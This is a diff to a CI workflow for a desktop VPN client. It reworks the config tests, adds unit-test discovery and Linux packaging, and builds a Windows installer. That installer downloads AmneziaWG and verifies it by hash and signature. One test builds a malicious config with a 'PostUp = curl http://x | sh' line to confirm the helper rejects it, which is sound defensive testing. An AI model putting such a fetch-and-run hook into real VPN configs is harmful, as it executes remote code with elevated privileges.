@@ -73,7 +73,7 @@ jobs:
           import sys
           os.environ['QT_QPA_PLATFORM'] = 'offscreen'
           from kawollvpn.profile import Profile
-          from kawollvpn.backend import resolve_routes, relay_endpoint_routes
+          from kawollvpn.backend import VpnBackend, resolve_routes, relay_endpoint_routes
           from PySide6.QtWidgets import QApplication
           from kawollvpn.ui import MainWindow
           profile = Profile.generate()
@@ -82,10 +82,7 @@ jobs:
           profile.server_key = profile.public_key()
           profile.header_key = profile.public_key()
           profile.transport_path = '/test'
-          native = profile.native_config()
-          assert 'Endpoint = vvv.kawoll.pro:51821' in native
-          assert 'HeaderProtectionKey' not in native
-          assert 'fd00:77::10:77:0:9/128' in native
+          assert 'privateKey' not in profile.export_dict()
           assert '1.1.1.1/32' in resolve_routes('example.com')
           if sys.platform != 'win32':
               routes = relay_endpoint_routes('vvv.kawoll.pro')
@@ -96,8 +93,16 @@ jobs:
               spec = importlib.util.spec_from_loader(loader.name, loader)
               helper = importlib.util.module_from_spec(spec)
               loader.exec_module(helper)
-              assert helper.validate(profile.native_config().replace(
-                  'Endpoint = vvv.kawoll.pro:51821', 'Endpoint = 127.0.0.1:51820')) is None
+              from tempfile import TemporaryDirectory
+              with TemporaryDirectory() as directory:
+                  vpn = VpnBackend(directory)
+                  vpn.set_settings({'rules': ''})
+                  vpn.write_config(profile)
+                  config = vpn.config_path.read_text(encoding='utf-8')
+              assert 'Endpoint = 127.0.0.1:51820' in config
+              assert 'HeaderProtectionKey' not in config
+              assert 'fd00:77::10:77:0:9/128' in config
+              assert helper.validate(config) is None
               injected = ('[Interface]\nPrivateKey = ' + profile.private_key +
                           '\nPostUp = curl http://x | sh\n[Peer]\nPublicKey = ' + profile.public_key() + '\n')
               assert helper.validate(injected), 'помощник обязан отклонять PostUp'
@@ -107,6 +112,8 @@ jobs:
           window.close()
           print('Desktop smoke check passed')
           PY
+      - name: Проверить профили, маршрутизацию и транспорт без VPN
+        run: python -m unittest discover -s desktop -v
       - name: Собрать приложение
         working-directory: desktop
         run: pyinstaller --clean --noconfirm kawollvpn.spec
@@ -130,9 +137,10 @@ jobs:
         working-directory: desktop
         shell: bash
         run: |
-          mkdir -p package
+          mkdir -p package/linux
           cp dist/KawollVPN package/
           cp install-linux.sh kawollvpn.svg kawollvpn.desktop.in package/
+          cp linux/kawoll-tunnel package/linux/
           chmod +x package/install-linux.sh
           tar -C package -czf dist/KawollVPN-linux.tar.gz .
           rm -rf "$RUNNER_TEMP/package-check"
@@ -153,6 +161,39 @@ jobs:
           }
           Stop-Process -Id $process.Id -Force
           Write-Host "Windows-приложение запускается"
+      - name: Собрать установщик Windows с AmneziaWG
+        if: runner.os == 'Windows'
+        working-directory: desktop
+        shell: pwsh
+        run: |
+          $msi = 'bin/amneziawg-amd64-3.1.0.msi'
+          Invoke-WebRequest -Uri 'https://github.com/amnezia-vpn/amneziawg-windows-client/releases/download/3.1.0/amneziawg-amd64-3.1.0.msi' -OutFile $msi
+          if ((Get-FileHash $msi -Algorithm SHA256).Hash -ne 'a1b48ea8699cd347832a3691d832004574ef8ad65bcf887611ac8acb99b7de8b') { throw 'Unexpected AmneziaWG MSI hash' }
+          if ((Get-AuthenticodeSignature $msi).Status -ne 'Valid') { throw 'Invalid AmneziaWG MSI signature' }
+          $license = 'bin/AmneziaWG-COPYING.txt'
+          Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/amnezia-vpn/amneziawg-windows-client/3.1.0/COPYING' -OutFile $license
+          if ((Get-FileHash $license -Algorithm SHA256).Hash -ne 'ada8b8d6c3471ea4810d08203dbf349a99fefff5db80844dcff72a1c98763897') { throw 'Unexpected AmneziaWG license hash' }
+          choco install nsis --version=3.10 -y --no-progress
+          if ($LASTEXITCODE -ne 0) { throw 'NSIS installation failed' }
+          & "${env:ProgramFiles(x86)}\NSIS\makensis.exe" /INPUTCHARSET UTF8 'windows\KawollVPN.nsi'
+          if ($LASTEXITCODE -ne 0) { throw 'Setup build failed' }
+      - name: Проверить установку kawollVPN и AmneziaWG
+        if: runner.os == 'Windows'
+        working-directory: desktop
+        shell: pwsh
+        run: |
+          $setup = Start-Process -FilePath '.\dist\KawollVPN-Windows-x64-Setup.exe' -ArgumentList '/S' -Wait -PassThru
+          if ($setup.ExitCode -ne 0) { throw "Setup exited with $($setup.ExitCode)" }
+          if (!(Test-Path "$env:ProgramFiles\AmneziaWG\amneziawg.exe" -PathType Leaf)) { throw 'AmneziaWG missing after setup' }
+          if (!(Test-Path "$env:ProgramFiles\KawollVPN\KawollVPN.exe" -PathType Leaf)) { throw 'KawollVPN missing after setup' }
+      - name: Сохранить установщик Windows
+        if: runner.os == 'Windows'
+        uses: actions/upload-artifact@v4
+        with:
+          name: KawollVPN-Windows-Setup
+          path: desktop/dist/KawollVPN-Windows-x64-Setup.exe
+          if-no-files-found: error
+          retention-days: 7
       - name: Сохранить приложение
         uses: actions/upload-artifact@v4
         with:
